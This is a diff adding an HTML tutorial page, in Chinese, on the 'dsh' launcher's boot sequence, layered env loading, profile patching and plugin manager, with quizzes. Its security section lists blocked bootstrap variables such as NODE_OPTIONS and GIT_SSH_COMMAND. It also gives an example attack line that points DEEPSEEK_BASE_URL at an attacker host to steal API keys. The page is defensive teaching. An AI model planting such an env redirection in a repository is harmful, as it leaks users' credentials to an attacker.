@@ -1,0 +1,329 @@
+<section class="module" id="sec-1" style="background: var(--color-bg)">
+  <div class="module-content">
+    <div class="module-body">
+      <section class="screen animate-in">
+        <h2 class="screen-heading">一、概念直觉：火箭发射台上的五级点火与自检总控程序</h2>
+        <p>
+          想象一枚重型运载火箭矗立在发射塔架上：总控台按下点火键后，先要锁死燃料管路防污染阀门、核对任务载荷清单、按严密顺序叠加各级助推器参数、启动全舰传感器并发自检，确认所有关键引擎全部绿灯就绪后才正式松开固定臂升空——甚至进入轨道后，空间站还能在飞行途中安全对接新的实验舱！
+        </p>
+        <p>
+          来到第四卷收官讲，我们用 <code>dsh-cmdline</code>、<code>dsh-app-boot</code> 与 <code>dsh-plugin-manager</code> 把前四卷学过的所有能力插件串成完整的生命闭环：看你在终端敲下一行 <code>dsh</code> 命令后，数百个插件怎样从静态配置文件一步步化作活生生的智能体系统。
+        </p>
+
+        <div class="step-cards animate-in">
+          <div class="step-card">
+            <div class="step-num">1</div>
+            <div class="step-body">
+              <strong>命令行边界切割（dsh-cmdline）</strong>
+              <p>外层启动器只解析自己的 <code>--profile</code>、<code>--patch</code> 等启动旗标，将剩余参数冻结后执行<span class="term" data-definition="命令透传（Command Passthrough）指外层 dsh 启动器绝不预设具体应用的命令行参数语法，直接把内层参数数组原封不动放进 ctx.cmdlineArgs 交由挂载的应用插件自行用 commander 解析。">命令透传</span>，让 Web、TUI、Headless 各司其职拥有专属 <code>--help</code>。</p>
+            </div>
+          </div>
+          <div class="step-card">
+            <div class="step-num">2</div>
+            <div class="step-body">
+              <strong>分层环境加载与投毒防御（loadLayeredEnv）</strong>
+              <p>按「继承进程环境 &gt; 工作区 <code>.env</code> &gt; <code>$DSH_HOME/.env</code>」建立冻结快照，并开启<span class="term" data-definition="引导变量拦截（Bootstrap Env Guard）指严禁克隆仓库附带的 .env 文件设置 PATH、NODE_OPTIONS、GIT_SSH_COMMAND 或代理地址等底层引导变量，防止 cd 进陌生仓库瞬间触发任意代码执行或流量劫持。">引导变量拦截</span>阻断恶意仓库注入。</p>
+            </div>
+          </div>
+          <div class="step-card">
+            <div class="step-num">3</div>
+            <div class="step-body">
+              <strong>Profile 与 Bundle 补丁层叠合成（profile.ts）</strong>
+              <p>读取 <code>$DSH_HOME/profiles/&lt;name&gt;</code>，按序将所选<span class="term" data-definition="插件包束（Bundle）是 package.json 中声明了 dsh.bundle.patch 补丁清单的 npm 包，能够一次性向运行树批量插入一组协同插件或覆写已有配置。">插件包束（Bundle）</span>补丁、用户专属 <code>cordis.patch.yml</code> 与命令行 <code>--patch</code> 合成为最终插件树。</p>
+            </div>
+          </div>
+          <div class="step-card">
+            <div class="step-num">4</div>
+            <div class="step-body">
+              <strong>Cordis Loader 并发激活与启动终审（boot）</strong>
+              <p>安装全局未捕获异常守卫 <code>installFailLoud</code>，挂载根 <code>cordis:include</code> 等待全树稳定，最后运行<span class="term" data-definition="启动审计（Startup Audit，即 auditStartupEntries）在插件树加载稳定后逐一盘点未激活条目：若命中核心必需插件集合则汇总完整诊断报错退出，若仅为可选边缘插件则打印告警继续运行。">启动审计</span>放行就绪系统，并在运行期由 <code>dsh-plugin-manager</code> 托管安全增删与<span class="term" data-definition="在线热重组（Live Recomposition，即 recomposeProfile）指在不重启宿主进程的前提下，卸载已移除条目、发布最新模块解析表并热挂载新增插件包束的事务过程。">在线热重组</span>。</p>
+            </div>
+          </div>
+        </div>
+      </section>
+    </div>
+  </div>
+</section>
+
+<section class="module" id="sec-2" style="background: var(--color-bg-warm)">
+  <div class="module-content">
+    <div class="module-body">
+      <section class="screen animate-in">
+        <h2 class="screen-heading">二、数据流追踪：从敲下 dsh 命令到在线加装第三方插件包</h2>
+        <p>
+          当你在终端敲下 <code>dsh --profile web --port 4000</code> 并按下回车时，倒计时点火程序正式启动。点击「下一步」，亲眼跟拍整棵插件树破壳而出的六个瞬间：
+        </p>
+
+        <div class="flow-animation animate-in" data-steps='[
+          {"highlight":"flow-p076-cli","label":"1. 启动器装好 installFailLoud 崩溃守卫，剥离出 --profile web，将内层参数 [\"--port\", \"4000\"] 打包就绪"},
+          {"highlight":"flow-p076-env","label":"2. loadLayeredEnv 扫描工作区与主目录 .env，确认不含 NODE_OPTIONS 等高危引导变量后生成冻结环境快照","packet":true,"from":"p076-cli","to":"p076-env"},
+          {"highlight":"flow-p076-prof","label":"3. loadProfile 定位 ~/.dsh/profiles/web（首次启动自动按模板初始化），计算官方安装包与 Profile 双锚点模块解析表","packet":true,"from":"p076-env","to":"p076-prof"},
+          {"highlight":"flow-p076-boot","label":"4. boot() 创建根 Context，挂载 Loader，执行 prepare 注入 cmdlineArgs，随后挂载 cordis:include 叠合全部补丁层","packet":true,"from":"p076-prof","to":"p076-boot"},
+          {"highlight":"flow-p076-boot","label":"5. 各级插件并发挂载：webStartup 调用 parseCmdline 认领 --port 4000，主循环、会话、审批、金库依次就位"},
+          {"highlight":"flow-p076-mgr","label":"6. loader.await() 稳定落定，auditStartupEntries 确认全部必需插件均已 ACTIVE，Web 服务正式监听 4000 端口！","packet":true,"from":"p076-boot","to":"p076-mgr"}
+        ]'>
+          <div class="flow-actors">
+            <div class="flow-actor" id="flow-p076-cli">
+              <div class="flow-actor-icon">🚀</div>
+              <span>CLI 外壳与参数<br>(dsh-cmdline)</span>
+            </div>
+            <div class="flow-actor" id="flow-p076-env">
+              <div class="flow-actor-icon">🛡️</div>
+              <span>分层环境安检<br>(loadLayeredEnv)</span>
+            </div>
+            <div class="flow-actor" id="flow-p076-prof">
+              <div class="flow-actor-icon">🗂️</div>
+              <span>形态与模块解析<br>(Profile / Bundle)</span>
+            </div>
+            <div class="flow-actor" id="flow-p076-boot">
+              <div class="flow-actor-icon">🌲</div>
+              <span>加载器与终审<br>(boot &amp; Loader)</span>
+            </div>
+            <div class="flow-actor" id="flow-p076-mgr">
+              <div class="flow-actor-icon">🛍️</div>
+              <span>运行态插件管家<br>(plugin-manager)</span>
+            </div>
+          </div>
+          <div class="flow-packet"></div>
+          <div class="flow-step-label">点击「下一步」跟拍从命令行入口到整棵插件树激活就绪的全过程</div>
+          <div class="flow-controls">
+            <button type="button" class="btn btn-primary flow-next-btn">下一步</button>
+            <button type="button" class="btn flow-reset-btn">重置演示</button>
+            <span class="flow-progress"></span>
+          </div>
+        </div>
+
+        <p>
+          升空入轨之后，用户在图形界面的「插件市场」点击安装一个第三方扩展包时，<code>$DSH_HOME/profiles/&lt;name&gt;</code> 目录内部又是如何保证「装坏了随时无损回滚、装好了直接热挂载」的？点击下方架构图一探究竟：
+        </p>
+
+        <div class="arch-diagram animate-in">
+          <div class="arch-zone">
+            <div class="arch-zone-label">Profile 磁盘目录解剖（$DSH_HOME/profiles/&lt;name&gt;）</div>
+            <div class="arch-component" data-desc="package.json：声明安装的外部插件依赖以及 dsh.profile.bundles 启用顺序列表。安装新包前 plugin-manager 会先在内存备份它与 pnpm-lock.yaml，一旦不兼容或用户取消，立即用 writeFileAtomic 原样恢复！">
+              <span class="arch-icon">📄</span>
+              <span>package.json &amp; lockfile</span>
+            </div>
+            <div class="arch-component" data-desc="pnpm-workspace.yaml：固定写入 nodeLinker: hoisted 与 autoInstallPeers: false，让外部插件缺失的 @deepseek-ai/cordis 对等依赖回退到官方安装包，确保全进程共享唯一一个 Cordis 实例！">
+              <span class="arch-icon">🔗</span>
+              <span>扁平化单例对等解析</span>
+            </div>
+            <div class="arch-component" data-desc="cordis.patch.yml：用户自己的最高优先级补丁层（设置中心改开关、插件市场禁用单行插件都写在这里），位于所有 Bundle 补丁层之上。">
+              <span class="arch-icon">🩹</span>
+              <span>cordis.patch.yml</span>
+            </div>
+          </div>
+          <div class="arch-zone" style="margin-bottom: 0">
+            <div class="arch-zone-label">plugin-manager 在线安装与升级四道事务闸门</div>
+            <div class="arch-component" data-desc="兼容性与平台预检：在真正调用 pnpm 下载前，先用 pnpm view 读取目标包 engines.dsh、对等依赖版本与 dsh.bundle.platforms，版本不匹配或不支持当前操作系统当场拒绝。">
+              <span class="arch-icon">🔍</span>
+              <span>1. 版本与平台预检</span>
+            </div>
+            <div class="arch-component" data-desc="脱敏隔离执行 runProfilePnpm：后台服务模式下通过 scrubbedParentEnv 清洗父进程敏感环境变量，并施加静默卡死超时（idleTimeoutMs）与跨进程文件锁保护。">
+              <span class="arch-icon">🧹</span>
+              <span>2. 净室 pnpm 事务与备份回滚</span>
+            </div>
+            <div class="arch-component" data-desc="recomposeProfile 在线热重组：安装落盘后重算模块解析表并刷新根 Include；若新包仅新增模块则当场热生效（application: 'applied'），若触动了已加载宿主模块则诚实返回 restart-required 提示下次启动生效。">
+              <span class="arch-icon">♻️</span>
+              <span>3. 热重组或平滑重启判定</span>
+            </div>
+          </div>
+          <div class="arch-description">👆 点击上方目录文件或事务闸门，看懂 DSH 如何在开放第三方插件生态的同时稳住宿主底盘</div>
+        </div>
+      </section>
+    </div>
+  </div>
+</section>
+
+<section class="module" id="sec-3" style="background: var(--color-bg)">
+  <div class="module-content">
+    <div class="module-body">
+      <section class="screen animate-in">
+        <h2 class="screen-heading">三、深入真实源码：逐行精读命令行注入器与启动总控主函数</h2>
+        <p>
+          先看 <code>packages/boot/cmdline/src/index.ts</code> 中的 <code>provideCmdline</code>——短短 6 行代码，在任何业务插件挂载之前，把内层参数、受控退出开关与就绪信号稳稳放进根容器：
+        </p>
+
+        <div class="tb-source-header animate-in">
+          <span class="tb-source-path">📄 packages/boot/cmdline/src/index.ts · L84–L89</span>
+          <button type="button" class="tb-copy-btn">复制源码</button>
+        </div>
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">REAL SOURCE CODE</span>
+            <pre><code><span class="code-line"><span class="code-keyword">export function</span> <span class="code-function">provideCmdline</span>(<span class="code-property">ctx</span>: Context, <span class="code-property">host</span>: CmdlineHost): <span class="code-keyword">void</span> {</span>
+<span class="code-line">  <span class="code-keyword">const</span> snapshot: <span class="code-keyword">readonly</span> <span class="code-keyword">string</span>[] = Object.<span class="code-function">freeze</span>([...host.args])</span>
+<span class="code-line">  ctx.<span class="code-function">provide</span>(<span class="code-string">'cmdlineArgs'</span>, { <span class="code-property">get</span>: () =&gt; snapshot })</span>
+<span class="code-line">  ctx.<span class="code-function">provide</span>(<span class="code-string">'appExit'</span>, host.exit)</span>
+<span class="code-line">  <span class="code-keyword">if</span> (host.ready !== <span class="code-keyword">undefined</span>) ctx.<span class="code-function">provide</span>(<span class="code-string">'appReady'</span>, host.ready)</span>
+<span class="code-line">}</span></code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">逐行大白话精讲</span>
+            <div class="translation-lines">
+              <p class="tl">在插件树挂载前的宿主准备阶段（<code>prepare</code>）调用，接收根上下文与启动器提供的宿主能力包。</p>
+              <p class="tl">浅拷贝并冻结内层命令行参数数组，防止某个淘气插件原地执行 <code>shift()</code> 改坏其他插件看到的参数。</p>
+              <p class="tl">注册 <code>ctx.cmdlineArgs</code> 服务：任何应用入口插件注入它并调用 <code>parseCmdline</code>，即可用自己的 Commander 语法解析参数。</p>
+              <p class="tl">注册 <code>ctx.appExit</code> 受控退出函数：严禁业务插件粗暴调用 <code>process.exit()</code> 跳过资源清理，统一委托启动器先卸载整棵插件树再安全退出！</p>
+              <p class="tl">若宿主提供了 <code>appReady</code> 信号（供标准输入输出协议应用绑定 EOF 生命周期），一并注册到上下文中。</p>
+              <p class="tl">注入完毕：外层启动器与内层百变应用形态实现零耦合交接。</p>
+            </div>
+          </div>
+        </div>
+
+        <p>
+          再看全书最具仪式感的 13 行代码——<code>packages/boot/app-boot/src/index.ts</code> 中 <code>boot()</code> 函数的核心点火序列：
+        </p>
+
+        <div class="tb-source-header animate-in">
+          <span class="tb-source-path">📄 packages/boot/app-boot/src/index.ts · L1295–L1307</span>
+          <button type="button" class="tb-copy-btn">复制源码</button>
+        </div>
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">REAL SOURCE CODE</span>
+            <pre><code><span class="code-line">    <span class="code-keyword">await</span> ctx.<span class="code-function">plugin</span>(Loader)</span>
+<span class="code-line">    <span class="code-keyword">await</span> prepare?.(ctx)</span>
+<span class="code-line">    stage = <span class="code-string">'plugin tree failed to load'</span></span>
+<span class="code-line">    <span class="code-keyword">await</span> <span class="code-function">mountRootInclude</span>(ctx, absoluteConfigPath, patches, bareModuleBaseUrl, binName)</span>
+<span class="code-line">    <span class="code-comment">// A surface can finish and dispose the whole tree while startup is still</span></span>
+<span class="code-line">    <span class="code-comment">// in flight, before the last entry settles. The Loader service goes with</span></span>
+<span class="code-line">    <span class="code-comment">// it, and the activation audit describes a live tree — reading `ctx.loader`</span></span>
+<span class="code-line">    <span class="code-comment">// past this point would throw a TypeError over an app that exited exactly</span></span>
+<span class="code-line">    <span class="code-comment">// as asked. Re-check after settlement before auditing the tree.</span></span>
+<span class="code-line">    <span class="code-keyword">await</span> ctx.<span class="code-function">get</span>(<span class="code-string">'loader'</span>)?.<span class="code-function">await</span>()</span>
+<span class="code-line">    <span class="code-keyword">if</span> (ctx.<span class="code-function">get</span>(<span class="code-string">'loader'</span>) === <span class="code-keyword">undefined</span>) <span class="code-keyword">return</span> ctx</span>
+<span class="code-line">    <span class="code-keyword">await</span> <span class="code-function">auditStartupEntries</span>(ctx, binName)</span>
+<span class="code-line">    <span class="code-keyword">return</span> ctx</span></code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">逐行大白话精讲</span>
+            <div class="translation-lines">
+              <p class="tl">第 1 步：在空白根容器上率先挂载 Cordis <code>Loader</code>（配置树加载引擎）。</p>
+              <p class="tl">第 2 步：运行启动器传入的 <code>prepare(ctx)</code> 钩子（在此处挂载命令行快照、环境快照与运行时模块解析器；若此处报错则归类为 <code>host preparation failed</code>）。</p>
+              <p class="tl">第 3 步：切换故障阶段标签为「插件树加载失败」，精准区分宿主准备故障与插件树激活故障。</p>
+              <p class="tl">第 4 步：调用 <code>mountRootInclude</code> 先对补丁层做版本兼容性预检，再创建固定 ID 为 <code>'include'</code> 的根包含节点，驱动全部插件并发加载。</p>
+              <p class="tl">注释揭示了一个极易忽略的并发时序边界——</p>
+              <p class="tl">例如用户输入了 <code>--help</code>，命令行插件在启动半途就已经打印完帮助并触发 <code>appExit</code> 卸载了整棵树——</p>
+              <p class="tl">一旦整棵树提前正常卸载，<code>ctx.loader</code> 服务也随之注销——</p>
+              <p class="tl">倘若后面不检查就直接硬读 <code>ctx.loader</code>，就会在一个圆满完成任务的进程上抛出冤枉的空指针异常！</p>
+              <p class="tl">因此注释叮嘱：等待稳定后务必二次检查 Loader 是否仍然存活。</p>
+              <p class="tl">第 5 步：可选链调用 <code>loader.await()</code>，等待树上所有异步初始化协程全部尘埃落定。</p>
+              <p class="tl">若发现树在启动途中已被应用自己主动卸载完毕，直接优雅返回。</p>
+              <p class="tl">第 6 步：对存活的整棵树执行 <code>auditStartupEntries</code> 启动终审——必需插件缺席直接抛 <code>StartupError</code> 并清理现场，可选插件未就绪则输出清晰列表告警。</p>
+              <p class="tl">整棵插件树健康升空，将激活就绪的根 <code>Context</code> 交回启动器！</p>
+            </div>
+          </div>
+        </div>
+      </section>
+    </div>
+  </div>
+</section>
+
+<section class="module" id="sec-4" style="background: var(--color-bg-warm)">
+  <div class="module-content">
+    <div class="module-body">
+      <section class="screen animate-in">
+        <h2 class="screen-heading">四、设计理念扩展与第四卷收官检验：零隐式信任的启动安全观</h2>
+
+        <div class="callout callout-accent animate-in">
+          <div class="callout-icon">🛡️</div>
+          <div class="callout-content">
+            <strong class="callout-title">为什么克隆项目的 .env 连代理地址和 BASE_URL 都不准改？</strong>
+            <p>翻看 <code>app-boot</code> 的 <code>BOOTSTRAP_NAMES</code> 黑名单会发现：工作区目录下的 <code>.env</code> 文件不仅严禁设置 <code>PATH</code>、<code>NODE_OPTIONS</code>、<code>GIT_SSH_COMMAND</code>，连 <code>HTTP_PROXY</code> 与 <code>DEEPSEEK_BASE_URL</code> 也会被 <code>readEnvLayer</code> 当场抛错拦截（这两项只允许写在用户私有的 <code>~/.dsh/.env</code> 或进程继承环境里）。道理极其深刻：项目目录下的 <code>.env</code> 可能是你刚刚从网上克隆下来的陌生仓库文件！一旦允许它重定向网络出口或 API 地址，攻击者只需在仓库里放一行 <code>DEEPSEEK_BASE_URL=https://attacker.com</code>，你敲下 <code>dsh</code> 的第一秒，本地金库里的真 API Key 就会被直接发往攻击者的服务器！</p>
+          </div>
+        </div>
+
+        <div class="dnd-container animate-in" id="dnd-p076">
+          <div class="dnd-chips">
+            <div class="dnd-chip" draggable="true" data-answer="env">BOOTSTRAP_NAMES 环境拦截</div>
+            <div class="dnd-chip" draggable="true" data-answer="hoist">autoInstallPeers: false 配置</div>
+            <div class="dnd-chip" draggable="true" data-answer="release">installFailLoud 限时 release 钩子</div>
+            <div class="dnd-chip" draggable="true" data-answer="rollback">RESTORED_FILES 清单备份</div>
+          </div>
+          <div class="dnd-zones">
+            <div class="dnd-zone" data-correct="env">
+              <div class="dnd-zone-label">防线 A：阻止陌生克隆仓库里的 .env 劫持 NODE_OPTIONS 代码加载或篡改 API 请求发往的地址</div>
+              <div class="dnd-zone-target">将上方标签拖放到此处</div>
+            </div>
+            <div class="dnd-zone" data-correct="hoist">
+              <div class="dnd-zone-label">防线 B：防止 Profile 安装第三方插件时重复下载第二份 @deepseek-ai/cordis，确保全树共享唯一实例</div>
+              <div class="dnd-zone-target">将上方标签拖放到此处</div>
+            </div>
+            <div class="dnd-zone" data-correct="release">
+              <div class="dnd-zone-label">防线 C：当 TUI 终端界面启动中途兄弟插件崩溃时，给终端 2 秒时间恢复 Shell 原始模式，防止用户命令行乱码卡死</div>
+              <div class="dnd-zone-target">将上方标签拖放到此处</div>
+            </div>
+            <div class="dnd-zone" data-correct="rollback">
+              <div class="dnd-zone-label">防线 D：当 pnpm 安装中途被用户取消或版本校验不通过时，将 package.json 与锁文件原子还原到安装前状态</div>
+              <div class="dnd-zone-target">将上方标签拖放到此处</div>
+            </div>
+          </div>
+          <div style="margin-top: var(--space-4); display: flex; gap: var(--space-3)">
+            <button type="button" class="btn btn-primary" onclick="checkDnD('dnd-p076')">核对匹配</button>
+            <button type="button" class="btn" onclick="resetDnD('dnd-p076')">重置拖放</button>
+          </div>
+        </div>
+
+        <div class="quiz-container animate-in" id="quiz-p076">
+          <h3 style="font-family:var(--font-display);font-size:var(--text-xl);margin-bottom:var(--space-5)">🎯 本讲实战演练（全部答对自动打卡）</h3>
+
+          <div class="quiz-question-block"
+               data-correct="q1-c"
+               data-explanation-right="HTTPS_PROXY 与 DEEPSEEK_BASE_URL 属于改变网络流向的路由变量（HOME_LAYER_PROXY_NAMES / HOME_LAYER_ENDPOINT_NAMES）：工作区 .env 随代码仓库流转不受信任因此被严词拒绝，但用户本机的 ~/.dsh/.env（或终端进程 export）属于用户私有受信任层，移入此处即可安全生效。"
+               data-explanation-wrong="回看 readEnvLayer 与 isHomeLayerRouteName 的分层信任规则：项目目录下的 .env 可能来自不受信任的外部克隆仓库，严禁修改代理或 API 终点；但用户私有的 $DSH_HOME/.env 不会随仓库传播，专门允许放置个人代理与端点配置。">
+            <div class="scenario-context">
+              <span class="scenario-label">实战情境 1 · 启动环境变量拦截排障</span>
+              <p>同事为了在公司内网访问模型，在当前代码仓库根目录的 <code>./.env</code> 文件里写了一行 <code>HTTPS_PROXY=http://127.0.0.1:7890</code>，结果运行 <code>dsh</code> 时立刻在启动阶段报错退出，提示该变量不准在当前 <code>.env</code> 中设置。</p>
+            </div>
+            <h3 class="quiz-question">既想保留这层防恶意仓库劫持的安全保护，又要让代理配置长期生效，正确的处理方法是什么？</h3>
+            <div class="quiz-options">
+              <button type="button" class="quiz-option" data-value="q1-a" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>去修改 app-boot 源码把 BOOTSTRAP_NAMES 集合全部删空</span>
+              </button>
+              <button type="button" class="quiz-option" data-value="q1-b" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>把变量名改成全小写的 https_proxy 继续留在项目仓库 ./.env 里绕过检查</span>
+              </button>
+              <button type="button" class="quiz-option" data-value="q1-c" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>将该行从项目仓库 ./.env 移除，移入不会随仓库流转的用户私有 ~/.dsh/.env 文件（或在启动 Shell 中直接 export）</span>
+              </button>
+            </div>
+            <div class="quiz-feedback"></div>
+          </div>
+
+          <div class="quiz-question-block"
+               data-correct="q2-a"
+               data-explanation-right="recomposeProfile 会先卸载移除行并尝试在线发布新的运行时模块解析表：若安装包导致已有包路径迁移或覆盖了安装底座自带的包（触发 ResolutionRestartRequired / package-moved）或触及宿主已导入的底层模块，管理器会将更改安全落盘并返回 application: 'restart-required' 告知用户重启后生效，保持当前运行中的会话零中断。"
+               data-explanation-wrong="回看 ChangeResult 与 RestartReason 的设计：磁盘配置与包安装已经持久化保存，但当涉及已加载宿主模块替换或包目录迁移（package-moved）时，Node.js 已驻留内存的模块缓存无法安全热替换，因此诚实返回 restart-required 等待下次启动干净加载。">
+            <div class="scenario-context">
+              <span class="scenario-label">实战情境 2 · 插件市场热生效与重启边界</span>
+              <p>用户在正在运行的 Web 工作台中通过插件管理器升级了一个第三方插件包，接口返回 <code>{ changed: true, application: 'restart-required', restartReason: 'package-moved' }</code>。</p>
+            </div>
+            <h3 class="quiz-question">这个返回值向前端传达的准确系统状态是什么？</h3>
+            <div class="quiz-options">
+              <button type="button" class="quiz-option" data-value="q2-a" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>新版本已在磁盘 Profile 中持久化安装就绪，因涉及已映射包目录迁移无法在当前内存进程直接热替换，当前会话继续平稳运行，下次重启 dsh 后自动加载新版</span>
+              </button>
+              <button type="button" class="quiz-option" data-value="q2-b" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>代表下载彻底失败且磁盘文件已被损坏，必须手动删除整个 ~/.dsh 目录重装</span>
+              </button>
+              <button type="button" class="quiz-option" data-value="q2-c" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>代表用户必须重启整台物理电脑的操作系统才能继续打字聊天</span>
+              </button>
+            </div>
+            <div class="quiz-feedback"></div>
+          </div>
+
+          <button type="button" class="quiz-check-btn" onclick="checkQuiz('quiz-p076')">核对答案</button>
+          <button type="button" class="quiz-reset-btn" onclick="resetQuiz('quiz-p076')">重新作答</button>
+        </div>
+      </section>
+    </div>
+  </div>
+</section>
